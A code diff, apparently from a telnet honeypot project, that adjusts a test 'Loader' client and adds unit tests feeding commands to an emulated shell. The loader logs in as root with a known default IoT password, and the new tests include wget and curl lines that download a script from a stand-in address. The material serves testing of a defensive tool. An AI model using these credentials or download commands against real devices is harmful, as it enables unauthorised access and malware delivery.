@@ -29,8 +29,8 @@ class Loader:
             w.write(b'root\r\n')
             await until(b'Password: ')
             w.write(b'xc3511\r\n')
-            got = await until(b'incorrect', b'# ')
-            if b'# ' in got:
+            got = await until(b'incorrect', b'>')
+            if b'>' in got:
                 break
             if b'login: ' not in got.split(b'incorrect')[1]:          # the next question can come in the same packet
                 await until(b'login: ')
@@ -39,8 +39,8 @@ class Loader:
             await asyncio.sleep(.1)
             w.write(b'\r\n')
             await until(b'# ')
-        w.write(b'exit\r\n')
-        await until(b'logout')
+        w.write(b'exit\r\nexit\r\n')
+        await until(b'-gw>exit')
         w.close()
 
 
@@ -125,6 +125,15 @@ class Lists(unittest.TestCase):
         self.assertEqual(story.lasted(v()), 'still here')
         self.assertEqual(story.lasted(v(t=time.time() - 9000)), 'cut off')
         self.assertEqual(story.lasted(v(self.one(ev='close', seconds=12.4, why='done'))), '12 s')
+
+    def test_letters_that_are_none(self):
+        """A program sends any bytes it likes, also in an address."""
+        for line in ('wget http://198.18.0.9/\udcff', 'busybox wget http://198.18.0.9/\udcff', 'curl -O http://198.18.0.9/\udcff.sh; ls; file *', 'which \udcff; dpkg -S \udcff; id \udcff; ssh \udcff@build-02; ping \udcff'):
+            say(sit('gpu', tty=True), line)
+
+    def test_an_option_without_its_value(self):
+        for line in ('xargs -a', 'xargs -P', 'choom -n'):
+            self.assertIn('option requires an argument', say(sit('gpu'), line), line)
 
 
 if __name__ == '__main__':
